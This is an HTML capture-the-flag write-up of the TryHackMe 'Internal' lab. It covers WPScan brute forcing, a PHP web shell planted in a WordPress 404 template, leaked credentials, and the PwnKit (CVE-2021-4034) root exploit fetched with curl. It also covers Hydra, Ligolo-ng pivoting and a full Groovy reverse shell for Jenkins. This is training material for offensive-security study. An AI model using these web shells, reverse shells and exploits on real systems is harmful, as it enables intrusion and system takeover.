@@ -1,0 +1,713 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>THM Internal — TryHackMe Writeup · Akshit</title>
+<meta name="description" content="THM Internal (OffSec Proving Grounds Play) — full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="theme-color" content="#030508">
+<meta name="color-scheme" content="dark">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%236ba3ff'/%3E%3Cpath d='M9 24 16 8l7 16M12 18h8' fill='none' stroke='%23fff' stroke-width='3' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E">
+<link rel="preload" href="../assets/fonts/grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../assets/css/style.css">
+<link rel="stylesheet" href="../assets/css/writeup.css">
+</head>
+<body class="wu-page">
+<div class="bg-orbs" aria-hidden="true"><i></i><i></i><i></i><i></i></div>
+<div class="bg-glow" aria-hidden="true"></div>
+<div class="noise" aria-hidden="true"></div>
+
+<header class="topbar scrolled">
+  <div class="wrap">
+    <a class="brand" href="../index.html" aria-label="Akshit — home"><span class="logo">A</span>Akshit</a>
+    <a class="btn-sm wu-back" href="../index.html#writeups">← all writeups</a>
+  </div>
+</header>
+
+<main class="wu-wrap">
+  <header class="wu-head">
+    <p class="eyebrow">TryHackMe · Linux</p>
+    <h1>THM Internal</h1>
+    <div class="wu-meta"><span class="wu-pill">Linux</span><span class="wu-date">2026-10-19</span></div>
+    <p class="wu-path">WPScan brute <span class="arr">→</span> theme-editor RCE <span class="arr">→</span> creds → aubreanna <span class="arr">→</span> SSH tunnel to Jenkins <span class="arr">→</span> PwnKit (CVE-2021-4034) <span class="arr">→</span> root</p>
+    <div class="tags"><span class="tag">Linux</span><span class="tag">WordPress</span><span class="tag">Pivoting</span><span class="tag">Jenkins</span><span class="tag">CVE-2021-4034</span></div>
+    <p class="wu-note">Capture flags are redacted. Lab IPs are on private training VPN ranges.</p>
+  </header>
+
+  <div class="wu-grid">
+    <aside class="wu-toc" aria-label="Contents"><p>contents</p><div class="toc">
+<ul>
+<li><a href="#1-reconnaissance">1. Reconnaissance</a></li>
+<li><a href="#2-initial-access-wordpress-brute-force-theme-editor-rce">2. Initial access — WordPress brute force + theme-editor RCE</a></li>
+<li><a href="#your-ip-or-domainnamewordpresswp-contentthemesthemename404php">(your ip or domainname)/wordpress/wp-content/themes/(themename)/404.php</a></li>
+<li><a href="#replace-the-id-with-your-url-encoded-reverse-shell">REPLACE THE id with your url encoded reverse shell</a><ul>
+<li><a href="#3-post-exploitation-enumeration">3. Post-exploitation enumeration</a></li>
+<li><a href="#4-privilege-escalation">4. Privilege Escalation</a></li>
+<li><a href="#lessons-learned">Lessons Learned</a></li>
+</ul>
+</li>
+</ul>
+</div>
+</aside>
+    <article class="wu-body">
+<p>A Linux box compromised through a <strong>WordPress</strong> admin login (brute-forced with WPScan), turned into RCE by planting a PHP web shell in the <code>404.php</code> theme template. Privilege escalation chains leaked credentials in <code>/opt/wp-save.txt</code> to pivot to <code>aubreanna</code>, then finishes with the <strong>PwnKit (CVE-2021-4034 / pkexec)</strong> local root exploit.</p>
+<p>10.49.181.144</p>
+<hr />
+<h2 id="1-reconnaissance">1. Reconnaissance</h2>
+<h3 id="nmap">Nmap</h3>
+<pre><code>sudo nmap --min-rate 10000 -sCV -p- -Pn 10.49.158.13
+
+</code></pre>
+<pre><code>┌──(kali㉿kali)-[~/Downloads]
+└─$ sudo nmap --min-rate 10000 -sCV -p- -Pn 10.49.158.13
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-10-19 23:51 -0400
+Nmap scan report for 10.49.158.13
+Host is up (0.042s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   2048 6e:fa:ef:be:f6:5f:98:b9:59:7b:f7:8e:b9:c5:62:1e (RSA)
+|   256 ed:64:ed:33:e5:c9:30:58:ba:23:04:0d:14:eb:30:e9 (ECDSA)
+|_  256 b0:7f:7f:7b:52:62:62:2a:60:d4:3d:36:fa:89:ee:ff (ED25519)
+80/tcp open  http    Apache httpd 2.4.29 ((Ubuntu))
+|_http-server-header: Apache/2.4.29 (Ubuntu)
+|_http-title: Apache2 Ubuntu Default Page: It works
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 16.20 seconds
+
+</code></pre>
+<h3 id="directory-brute-forcing">Directory brute forcing</h3>
+<blockquote>
+<p><strong>RUN AGAINST ALL PORTS RUNNING HTTP</strong></p>
+</blockquote>
+<p>Quick initial scan:</p>
+<pre><code>sudo gobuster dir -w /usr/share/wordlists/dirb/common.txt -t 50 -u 10.49.181.144
+
+</code></pre>
+<pre><code>
+┌──(kali㉿kali)-[~/Downloads]
+└─$ sudo gobuster dir -w /usr/share/wordlists/dirb/common.txt -t 50 -u 10.49.158.13
+===============================================================
+Gobuster v3.8.2
+by OJ Reeves (@TheColonial) &amp; Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://10.49.158.13
+[+] Method:                  GET
+[+] Threads:                 50
+[+] Wordlist:                /usr/share/wordlists/dirb/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.8.2
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+.htpasswd            (Status: 403) [Size: 277]
+.htaccess            (Status: 403) [Size: 277]
+blog                 (Status: 301) [Size: 311] [--&gt; http://10.49.158.13/blog/]
+.hta                 (Status: 403) [Size: 277]
+index.html           (Status: 200) [Size: 10918]
+javascript           (Status: 301) [Size: 317] [--&gt; http://10.49.158.13/javascript/]
+phpmyadmin           (Status: 301) [Size: 317] [--&gt; http://10.49.158.13/phpmyadmin/]
+server-status        (Status: 403) [Size: 277]
+wordpress            (Status: 301) [Size: 316] [--&gt; http://10.49.158.13/wordpress/]
+Progress: 4613 / 4613 (100.00%)
+===============================================================
+Finished
+===============================================================
+
+</code></pre>
+<p>Enumerate the WordPress directory:</p>
+<pre><code>sudo gobuster dir -w /usr/share/wordlists/dirb/common.txt -t 50 -u http://10.49.158.13/wordpress/
+
+</code></pre>
+<pre><code>┌──(kali㉿kali)-[~/Downloads]
+└─$ sudo gobuster dir -w /usr/share/wordlists/dirb/common.txt -t 50 -u http://10.49.158.13/wordpress/
+===============================================================
+Gobuster v3.8.2
+by OJ Reeves (@TheColonial) &amp; Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://10.49.158.13/wordpress/
+[+] Method:                  GET
+[+] Threads:                 50
+[+] Wordlist:                /usr/share/wordlists/dirb/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.8.2
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+.hta                 (Status: 403) [Size: 277]
+.htpasswd            (Status: 403) [Size: 277]
+.htaccess            (Status: 403) [Size: 277]
+index.php            (Status: 301) [Size: 0] [--&gt; http://10.49.158.13/wordpress/]
+wp-content           (Status: 301) [Size: 327] [--&gt; http://10.49.158.13/wordpress/wp-content/]
+wp-admin             (Status: 301) [Size: 325] [--&gt; http://10.49.158.13/wordpress/wp-admin/]
+wp-includes          (Status: 301) [Size: 328] [--&gt; http://10.49.158.13/wordpress/wp-includes/]
+xmlrpc.php           (Status: 405) [Size: 42]
+Progress: 4613 / 4613 (100.00%)
+===============================================================
+Finished
+===============================================================
+
+</code></pre>
+<p><img loading="lazy" decoding="async" alt="thm-internal screenshot 1" src="img/thm-internal/01.webp" /></p>
+<p>Tried default creds here, didn't work. So now we visit:</p>
+<pre><code>http://10.49.158.13/wordpress/
+
+</code></pre>
+<p><img loading="lazy" decoding="async" alt="thm-internal screenshot 2" src="img/thm-internal/02.webp" /></p>
+<blockquote>
+<p><strong>Note — virtual host hint:</strong> when you enter an IP in the browser and it loads for a long time and then errors, and on the bottom left/right it says "looking up <code>&lt;domain.name&gt;</code>", then add that to <code>/etc/hosts</code>:
+<code>sudo nano /etc/hosts</code>
+Add line:
+<code>&lt;ip address&gt;  &lt;domain.name&gt;</code></p>
+</blockquote>
+<p>So we add <code>internal.thm</code> to <code>/etc/hosts</code>. Now <code>http://10.49.158.13/wordpress/wp-admin/</code> loads.</p>
+<hr />
+<h2 id="2-initial-access-wordpress-brute-force-theme-editor-rce">2. Initial access — WordPress brute force + theme-editor RCE</h2>
+<p>Default creds don't work, so we brute force with username <code>admin</code>.</p>
+<p><img loading="lazy" decoding="async" alt="thm-internal screenshot 3" src="img/thm-internal/03.webp" /></p>
+<blockquote>
+<p><strong>Brute force on a WordPress login page:</strong> if you only use username <code>admin</code>:
+<code>echo admin &gt; userlist.txt</code></p>
+</blockquote>
+<pre><code>wpscan --url http://internal.thm/blog/wp-login.php -U userlist.txt --passwords /usr/share/wordlists/rockyou.txt
+
+</code></pre>
+<pre><code>[+] Performing password attack on Xmlrpc against 1 user/s
+[SUCCESS] - admin / my2boys                                                                     
+Trying admin / bratz1 Time: 00:01:25 &lt;                 &gt; (3885 / 14348277)  0.02%  ETA: ??:??:??
+
+[!] Valid Combinations Found:
+ | Username: admin, Password: my2boys
+
+</code></pre>
+<p>We found the password for <code>admin</code>:</p>
+<p><img loading="lazy" decoding="async" alt="thm-internal screenshot 4" src="img/thm-internal/04.webp" /></p>
+<p>We logged in as admin.</p>
+<blockquote>
+<p><strong>After you log in to WordPress as admin — get a web shell:</strong>
+Search Google for <code>wordpress rev shell 404 page</code>, OR:
+Go to <strong>Appearance &gt; Editor</strong> (on left). Select theme to edit: <strong>Twenty Seventeen</strong> (on right) &gt; click select next to it. Select <strong>"Theme File" &gt; 404 Template</strong>.</p>
+<p>Now completely replace the contents of <strong>Twenty Seventeen: 404 Template (404.php)</strong> with:
+<code>&lt;?=`$_GET[0]`?&gt;</code>
+Click <strong>update file</strong> at the bottom.</p>
+<p>Now from the main URL (NOT the current editor URL), visit in a browser:
+```
+http://10.49.158.13/wordpress/wp-content/themes/twentyseventeen/404.php?0=id</p>
+<h1 id="your-ip-or-domainnamewordpresswp-contentthemesthemename404php">(your ip or domainname)/wordpress/wp-content/themes/(themename)/404.php</h1>
+<p><code>``
+It should execute the command</code>id`.</p>
+<p>Now go to https://www.revshells.com/, make a reverse shell of <code>Python3 #1</code>, URL-encode it, and copy the encoded payload. Start a listener:
+<code>rlwrap -cAr nc -lvnp 4444</code>
+Then in the same browser tab visit:
+```
+http://10.49.158.13/wordpress/wp-content/themes/twentyseventeen/404.php?0=id</p>
+<h1 id="replace-the-id-with-your-url-encoded-reverse-shell">REPLACE THE <code>id</code> with your url encoded reverse shell</h1>
+<p>```
+You will get a reverse shell back.</p>
+</blockquote>
+<h3 id="stabilise-shell">==🔵Stabilise Shell:==</h3>
+<p>Enter one by one:</p>
+<pre><code>python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'
+Ctrl+Z
+stty raw -echo; fg
+export TERM=xterm
+
+</code></pre>
+<hr />
+<h2 id="3-post-exploitation-enumeration">3. Post-exploitation enumeration</h2>
+<p>Read the WordPress config:</p>
+<pre><code>www-data@internal:/var/www/html/wordpress/wp-content/themes/twentyseventeen$ cat /var/www/html/wordpress/wp-config.php
+ /var/www/html/wordpress/wp-config.php
+&lt;?php
+/**
+ * The base configuration for WordPress
+ *
+ * The wp-config.php creation script uses this file during the
+ * installation. You don't have to use the web site, you can
+ * copy this file to &quot;wp-config.php&quot; and fill in the values.
+ *
+ * This file contains the following configurations:
+ *
+ * * MySQL settings
+ * * Secret keys
+ * * Database table prefix
+ * * ABSPATH
+ *
+ * @link https://wordpress.org/support/article/editing-wp-config-php/
+ *
+ * @package WordPress
+ */
+
+// ** MySQL settings - You can get this info from your web host ** //
+/** The name of the database for WordPress */
+define( 'DB_NAME', 'wordpress' );
+
+/** MySQL database username */
+define( 'DB_USER', 'wordpress' );
+
+/** MySQL database password */
+define( 'DB_PASSWORD', 'wordpress123' );
+
+/** MySQL hostname */
+define( 'DB_HOST', 'localhost' );
+
+/** Database Charset to use in creating database tables. */
+define( 'DB_CHARSET', 'utf8mb4' );
+
+/** The Database Collate type. Don't change this if in doubt. */
+define( 'DB_COLLATE', '' );
+
+/**#@+
+ * Authentication Unique Keys and Salts.
+ *
+ * Change these to different unique phrases!
+ * You can generate these using the {@link https://api.wordpress.org/secret-key/1.1/salt/ WordPress.org secret-key service}
+ * You can change these at any point in time to invalidate all existing cookies. This will force all users to have to log in again.
+ *
+ * @since 2.6.0
+ */
+define( 'AUTH_KEY',         'No9]-c] _7M5ae[&amp;|ow)97dfBLUV1G8AakB)?#XIN:W`y4?tgN,DOoC8 mD/)8vh' );
+define( 'SECURE_AUTH_KEY',  'xs.zSjNj^a: zpzBLb@r[u65WA9uNd:vLXtLs^&gt;@q38*x.kVxr g,yoGlOpd%Xde' );
+define( 'LOGGED_IN_KEY',    'rZU=&gt;v+8g,ey/*Q;c**79^K14&amp;M@2-IDB)DknMf7&lt;a/;hviCw?kRv=MW5lk.vSoG' );
+define( 'NONCE_KEY',        '8v={}7jgkSu|D[Nfy]y}&gt;MX}60oSjSMn^qC2rW%V,3|Fg0TJrB6m4}Mb&gt;V@[pZ&lt;w' );
+define( 'AUTH_SALT',        'ASOB&gt;S,c3MiYiYSh!;My@BaY7MYRQRI}/~ZC6k?9^e7/jCB00r@Z0)Oe@gQ8Trk*' );
+define( 'SECURE_AUTH_SALT', 'd(=umc=!qOCnjIvr~_T_(Ia5.mG6VGF~ktdtt1uzj6A$KJsEAAA5k7.(zFgLa96[' );
+define( 'LOGGED_IN_SALT',   '~A,!e|5RGqu!KB=/1R4TN_tcGuK}+]]I_p`FZ[(~L0rv_OY#EItD)tC [hM|l|0z' );
+define( 'NONCE_SALT',       'H+T|fK,+u K}_qDTs,ob{,h0TLbd}#pwksNuBzu9~Kw&lt;GcDnJiMYm}[AvPQVTr_,' );
+
+/**#@-*/
+
+/**
+ * WordPress Database Table prefix.
+ *
+ * You can have multiple installations in one database if you give each
+ * a unique prefix. Only numbers, letters, and underscores please!
+ */
+$table_prefix = 'wp_';
+
+/**
+ * For developers: WordPress debugging mode.
+ *
+ * Change this to true to enable the display of notices during development.
+ * It is strongly recommended that plugin and theme developers use WP_DEBUG
+ * in their development environments.
+ *
+ * For information on other constants that can be used for debugging,
+ * visit the documentation.
+ *
+ * @link https://wordpress.org/support/article/debugging-in-wordpress/
+ */
+define( 'WP_DEBUG', false );
+
+/* That's all, stop editing! Happy publishing. */
+
+/** Absolute path to the WordPress directory. */
+if ( ! defined( 'ABSPATH' ) ) {
+        define( 'ABSPATH', __DIR__ . '/' );
+}
+
+/** Sets up WordPress vars and included files. */
+require_once ABSPATH . 'wp-settings.php';
+
+</code></pre>
+<p>We note the DB creds (<code>wordpress:wordpress123</code>). Enumerate local users and the DB:</p>
+<pre><code>www-data@internal:/var/www/html/wordpress/wp-content/themes/twentyseventeen$ cat /etc/passwd | grep -E '/bin/bash|/bin/sh'
+ /etc/passwd | grep -E '/bin/bash|/bin/sh'
+root:x:0:0:root:/root:/bin/bash
+aubreanna:x:1000:1000:aubreanna:/home/aubreanna:/bin/bash
+www-data@internal:/var/www/html/wordpress/wp-content/themes/twentyseventeen$ ls -la /home/aubreanna
+-la /home/aubreanna
+ls: cannot open directory '/home/aubreanna': Permission denied
+www-data@internal:/var/www/html/wordpress/wp-content/themes/twentyseventeen$ mysql -u wordpress -pwordpress123 -D wordpress
+ql -u wordpress -pwordpress123 -D wordpress
+mysql: [Warning] Using a password on the command line interface can be insecure.
+Reading table information for completion of table and column names
+You can turn off this feature to get a quicker startup with -A
+
+Welcome to the MySQL monitor.  Commands end with ; or \g.
+Your MySQL connection id is 29709
+Server version: 5.7.31-0ubuntu0.18.04.1 (Ubuntu)
+
+Copyright (c) 2000, 2020, Oracle and/or its affiliates. All rights reserved.
+
+Oracle is a registered trademark of Oracle Corporation and/or its
+affiliates. Other names may be trademarks of their respective
+owners.
+
+Type 'help;' or '\h' for help. Type '\c' to clear the current input statement.
+
+mysql&gt; SHOW TABLES;
+SHOW TABLES;
++-----------------------+
+| Tables_in_wordpress   |
++-----------------------+
+| wp_commentmeta        |
+| wp_comments           |
+| wp_links              |
+| wp_options            |
+| wp_postmeta           |
+| wp_posts              |
+| wp_term_relationships |
+| wp_term_taxonomy      |
+| wp_termmeta           |
+| wp_terms              |
+| wp_usermeta           |
+| wp_users              |
++-----------------------+
+12 rows in set (0.00 sec)
+
+mysql&gt; SELECT ID, user_login, user_pass FROM wp_users;
+SELECT ID, user_login, user_pass FROM wp_users;
++----+------------+------------------------------------+
+| ID | user_login | user_pass                          |
++----+------------+------------------------------------+
+|  1 | admin      | $P$BOFWK.UcwNR/tV/nZZvSA6j3bz/WIp/ |
++----+------------+------------------------------------+
+1 row in set (0.00 sec)
+
+mysql&gt; SELECT option_name, option_value
+FROM wp_options
+WHERE option_name IN ('siteurl', 'home');
+SELECT option_name, option_value
+    -&gt; FROM wp_options
+    -&gt; WHERE option_name IN ('siteurl', 'home');
++-------------+--------------------------+
+| option_name | option_value             |
++-------------+--------------------------+
+| home        | http://internal.thm/blog |
+| siteurl     | http://internal.thm/blog |
++-------------+--------------------------+
+2 rows in set (0.00 sec)
+
+mysql&gt; SELECT ID, post_title, post_type
+FROM wp_posts
+WHERE post_status = 'publish';
+SELECT ID, post_title, post_type
+    -&gt; FROM wp_posts
+    -&gt; WHERE post_status = 'publish';
++----+--------------+-----------+
+| ID | post_title   | post_type |
++----+--------------+-----------+
+|  1 | Hello world! | post      |
+|  2 | Sample Page  | page      |
++----+--------------+-----------+
+2 rows in set (0.00 sec)
+
+mysql&gt; 
+
+</code></pre>
+<pre><code>mysql&gt; exit
+exit
+Bye
+www-data@i
+
+</code></pre>
+<hr />
+<h2 id="4-privilege-escalation">4. Privilege Escalation</h2>
+<p>Transfer LinPEAS (and PwnKit) to the victim:</p>
+<blockquote>
+<p>Linpeas: https://github.com/peass-ng/PEASS-ng/releases
+Download "linpeas.sh" to the victim machine:
+<code>cd /tmp
+python3 -m http.server 80
+curl http://192.168.142.71/PwnKit -o PwnKit
+chmod +x PwnKit
+./PwnKit</code></p>
+</blockquote>
+<h3 id="step-1-leaked-creds-in-opt-user-aubreanna">Step 1 — leaked creds in <code>/opt</code> (→ user <code>aubreanna</code>)</h3>
+<pre><code>cd opt
+www-data@internal:/opt$ ls
+ls
+containerd  wp-save.txt
+www-data@internal:/opt$ cat wp-save.txt
+cat wp-save.txt
+Bill,
+
+Aubreanna needed these credentials for something later.  Let her know you have them and where they are.
+
+aubreanna:bubb13guM!@#123
+www-data@internal:/opt$ 
+
+</code></pre>
+<p>Switch to <code>aubreanna</code>:</p>
+<pre><code>aubreanna:bubb13guM!@#123
+www-data@internal:/opt$ su aubreanna
+su aubreanna
+Password: bubb13guM!@#123
+
+aubreanna@internal:/opt$ 
+
+</code></pre>
+<p>Grab the user flag and note the Jenkins hint:</p>
+<pre><code>aubreanna@internal:~$ ls
+ls
+jenkins.txt  snap  user.txt
+aubreanna@internal:~$ cat userlist.txt 
+cat userlist.txt 
+cat: userlist.txt: No such file or directory
+aubreanna@internal:~$ cat user.txt
+cat user.txt
+[flag redacted]
+aubreanna@internal:~$ 
+
+</code></pre>
+<pre><code>aubreanna@internal:~$ cat jenkins.txt
+cat jenkins.txt
+Internal Jenkins service is running on 172.17.0.2:8080
+aubreanna@internal:~$ 
+
+</code></pre>
+<h3 id="step-2-pwnkit-cve-2021-4034-pkexec-root">Step 2 — PwnKit (CVE-2021-4034 / pkexec) → root</h3>
+<pre><code>aubreanna@internal:~/CVE-2021-4034-main$ curl http://192.168.142.71/PwnKit -o PwnKit
+nKit http://192.168.142.71/PwnKit -o Pwn
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100 18040  100 18040    0     0  98579      0 --:--:-- --:--:-- --:--:-- 98043
+aubreanna@internal:~/CVE-2021-4034-main$ ls
+ls
+'GCONV_PATH=.'   PwnKit            cve-2021-4034.sh   fake_exe
+ LICENSE         README.md         dry-run            pwnkit.c
+ Makefile        cve-2021-4034.c   expl.sh
+aubreanna@internal:~/CVE-2021-4034-main$ chmod +x ./PwnKit
+chmod +x ./PwnKit
+aubreanna@internal:~/CVE-2021-4034-main$ ./PwnKit
+./PwnKit
+root@internal:/home/aubreanna/CVE-2021-4034-main# ls
+ls
+LICENSE   PwnKit     cve-2021-4034.c   dry-run  fake_exe
+Makefile  README.md  cve-2021-4034.sh  expl.sh  pwnkit.c
+root@internal:/home/aubreanna/CVE-2021-4034-main# whoami
+whoami
+root
+root@internal:/home/aubreanna/CVE-2021-4034-main# cd ~
+cd ~
+root@internal:~# ls
+ls
+root.txt  snap
+root@internal:~# cat root.txt
+cat root.txt
+[flag redacted]
+
+</code></pre>
+<blockquote>
+<p><strong>PwnKit reference (ly4k):</strong> https://github.com/ly4k/PwnKit
+<code>curl -fsSL https://raw.githubusercontent.com/ly4k/PwnKit/main/PwnKit -o PwnKit
+chmod +x ./PwnKit
+./PwnKit # interactive shell
+./PwnKit 'id' # single command</code></p>
+</blockquote>
+<hr />
+<h2 id="lessons-learned">Lessons Learned</h2>
+<ul>
+<li><strong>A slow page with "looking up <code>&lt;domain&gt;</code>" is a vhost hint</strong> — add the domain to <code>/etc/hosts</code> so WordPress serves the real site.</li>
+<li><strong>WPScan brute force</strong> cracked <code>admin:my2boys</code> quickly against <code>rockyou.txt</code>.</li>
+<li><strong>Admin WordPress access → RCE via the Theme Editor.</strong> Overwriting <code>404.php</code> with <code>&lt;?=</code>$_GET[0]<code>?&gt;</code> gives a command-execution endpoint; feed it a URL-encoded reverse shell.</li>
+<li><strong>Always read <code>wp-config.php</code> and poke around <code>/opt</code>.</strong> The <code>/opt/wp-save.txt</code> note leaked <code>aubreanna</code>'s password for the next pivot.</li>
+<li><strong>Unpatched polkit = instant root (CVE-2021-4034 / PwnKit).</strong> A near-universal Linux local privesc at the time; keep the compiled binary handy.</li>
+</ul>
+<hr />
+<p>ALTERNATIVE : HYDRA , LIGOLO , JENKINS : </p>
+<h4 id="brute-force-web-login-pages">==🔵Brute Force web login pages==</h4>
+<p>open burp suite &gt; proxy &gt; intercept
+you have to capture the <code>POST</code> request first to the login page after submitting dummy creds</p>
+<pre><code>hydra -l admin -P /usr/share/wordlists/rockyou.txt 172.17.0.2 -s 8080 http-post-form &quot;&lt;LOGIN FORM LINK&gt;:&lt;COMPLETE_POST_PARAMETERS&gt;:F=&lt;FAILURE_TEXT&gt;&quot;
+
+</code></pre>
+<p>for <code>&lt;LOGIN FORM LINK&gt;</code> : 
+see the login form link from the burpsuite first line ex. <code>POST /j_acegi_security_check HTTP/1.1</code>
+so it will be <code>/j_acegi_security_check</code> 
+also , if the login form link has the login page in a subdomain ex. <code>http://10.10.10.10/login</code> then the <code>/login</code> from here will get pre-pended to the <code>&lt;LOGIN FORM LINK&gt;</code>
+so <code>/j_acegi_security_check</code> will become <code>/login/j_acegi_security_check</code></p>
+<p>for <code>&lt;COMPLETE_POST_PARAMETERS&gt;</code>
+From your burp suite post request , check the line in which the password is going
+paste the whole line here
+and around your password you entered , make it ^PASS^ and for username make it ^USER^ (if you want to brute force the username too)</p>
+<p>for the <code>&lt;FAILURE_TEXT&gt;</code> :
+enter any message you see on the website if you enter the wrong credentials
+ex. <code>Login failed</code>
+hydra will check for every entry if that string appears or not , put it in <code>&lt;FAILURE_TEXT&gt;</code></p>
+<p>For a single username : <code>-l admin</code>
+for a list of usernames : <code>-L usernames.txt</code></p>
+<h3 id="ligolo-ng">==🟢Ligolo-NG==</h3>
+<p>TUNNEL ALL YOUR TRAFFIC THROUGH THIS MACHINE</p>
+<p>Ligolo-ng creates a virtual network interface (TUN) on your attacking machine.
+You add routes to internal subnets, allowing applications to communicate through the tunnel without individually configuring SOCKS support.
+1. You don't have to prepend every single command with <code>proxychains</code>
+2. don't need to set up foxy proxy for websites and then remove it for google search
+3. it is faster than proxy chains</p>
+<p>Download : </p>
+<pre><code>https://github.com/nicocha30/ligolo-ng/releases
+
+</code></pre>
+<p>Download the agent : (this will be on the victim machine to connect back to us)</p>
+<pre><code>ligolo-ng_agent_0.9.2_linux_amd64.tar.gz
+
+</code></pre>
+<p>Download the proxy : </p>
+<pre><code>ligolo-ng_proxy_0.9.2_linux_amd64.tar.gz
+
+</code></pre>
+<p>To unzip : </p>
+<pre><code>tar -xvzf ligolo-ng_proxy_0.9.2_linux_amd64.tar.gz
+tar -xvzf ligolo-ng_agent_0.9.2_linux_amd64.tar.gz
+
+</code></pre>
+<p>Transfer the agent to the victim Linux machine :</p>
+<pre><code>python3 -m http.server 80
+curl &lt;KALI IP&gt;/agent -o agent
+chmod +x agent
+
+</code></pre>
+<p>On kali/attacker machine :</p>
+<pre><code>sudo ./proxy -selfcert
+
+</code></pre>
+<p>Enable Ligolo-ng WebUI? No
+Allow CORS Access from https://webui.ligolo.ng? No</p>
+<p>On victim :</p>
+<pre><code>./agent -connect &lt;KALI IP&gt;:11601 -ignore-cert
+
+</code></pre>
+<p>Go back to the terminal running Ligolo-ng proxy.
+At the Ligolo prompt, execute:</p>
+<pre><code>interface_create --name ligolo
+
+</code></pre>
+<p>on kali ligolo session : </p>
+<pre><code>session
+
+</code></pre>
+<p>it will ask to specify the session 
+ex. enter <code>1</code> </p>
+<p>Before adding a route, go back to your compromised target shell and execute:
+Ways to find routes to add :</p>
+<pre><code>ip a
+cat /proc/net/fib_trie
+cat /proc/net/dev
+cat /proc/net/arp
+
+</code></pre>
+<p>You should find a route similar to:</p>
+<pre><code>172.17.0.0/16 dev docker0
+
+</code></pre>
+<p>Add the Route Through Ligolo
+Back in the Ligolo proxy terminal, execute:</p>
+<pre><code>interface_add_route --name ligolo --route 172.17.0.0/16
+
+</code></pre>
+<p>NOTE : IF YOUR KALI ALREADY HAS A <code>docker0:172.17.0.0/16</code> interface , it will overlap with the ligolo tunnel so use <code>another route subnet/specific ip and subnet</code> in ligolo
+Add a /32 route : Route only Jenkins through Ligolo:</p>
+<pre><code>interface_add_route --name ligolo --route 172.17.0.2/32
+
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Route</th>
+<th>What it covers</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>172.17.0.2/32</code></td>
+<td>Only Jenkins</td>
+</tr>
+<tr>
+<td><code>172.17.0.0/24</code></td>
+<td>172.17.0.1 – 172.17.0.254</td>
+</tr>
+<tr>
+<td><code>172.17.0.0/16</code></td>
+<td>172.17.0.1 – 172.17.255.254</td>
+</tr>
+</tbody>
+</table>
+<p>Now activate the tunnel:</p>
+<pre><code>start
+
+</code></pre>
+<p>Your Ligolo tunnel should now be active.</p>
+<p>NOW YOU CAN RUN ANY COMMAND FROM KALI</p>
+<h4 id="jenkins">==🔵Jenkins :==</h4>
+<p>Brute force the login form using hydra
+with username as <code>admin</code></p>
+<p>Once Hydra discovers the valid credentials, log in:
+We now have access to the Jenkins dashboard.</p>
+<p>Jenkins provides a Script Console that allows administrators to execute Groovy scripts on the Jenkins server.
+Navigate to:</p>
+<pre><code>Manage Jenkins → Script Console
+
+</code></pre>
+<p>The console allows arbitrary command execution with the privileges of the Jenkins process.</p>
+<p>start a listener on Kali:</p>
+<pre><code>nc -lvnp 4445
+
+</code></pre>
+<p>Get your VPN IP:</p>
+<pre><code>ip -br a
+
+</code></pre>
+<p>In the Jenkins Script Console, execute the following Groovy reverse shell:
+change <code>"YOUR_TUN0_IP"</code> here</p>
+<pre><code>String host=&quot;YOUR_TUN0_IP&quot;;
+int port=4445;
+String cmd=&quot;/bin/bash&quot;;
+
+Process p=new ProcessBuilder(cmd)
+    .redirectErrorStream(true).start();
+
+Socket s=new Socket(host,port);
+
+InputStream pi=p.getInputStream(),
+pe=p.getErrorStream(),
+si=s.getInputStream();
+
+OutputStream po=p.getOutputStream(),
+so=s.getOutputStream();
+
+while(!s.isClosed()){
+    while(pi.available()&gt;0)so.write(pi.read());
+    while(pe.available()&gt;0)so.write(pe.read());
+    while(si.available()&gt;0)po.write(si.read());
+
+    so.flush();
+    po.flush();
+    Thread.sleep(50);
+
+    try{
+        p.exitValue();
+        break;
+    }catch(Exception e){}
+}
+
+p.destroy();
+s.close();
+
+</code></pre>
+<p>Click Run.
+Our Netcat listener should receive a connection.</p>
+<p>Check whether we are inside a Docker container:</p>
+<pre><code>ls -la /.dockerenv
+
+</code></pre>
+<p>The presence of <code>/.dockerenv</code> indicates that we are operating inside a Docker container.</p>
+<p>Now investigate <code>/opt</code>:</p>
+<pre><code>cd /opt
+ls -la
+
+</code></pre>
+<p>==🔴REMEMBER TO RETURN TO THE PREVIOUS USER IF YOU FOUND ANY CREDENTIALS HERE AND THEN TRY IT ON THE ORIGINAL USER THROUGH WHICH YOU PIVOTED TO JENKINS IN THE FIRST PLACE
+Return to the SSH session running as <code>&lt;ORIGINAL USERNAME&gt;</code> on the original target machine.==</p>
+    </article>
+  </div>
+
+  <footer class="wu-foot"><a class="btn" href="../index.html#writeups">← Back to all writeups</a></footer>
+</main>
+</body>
+</html>
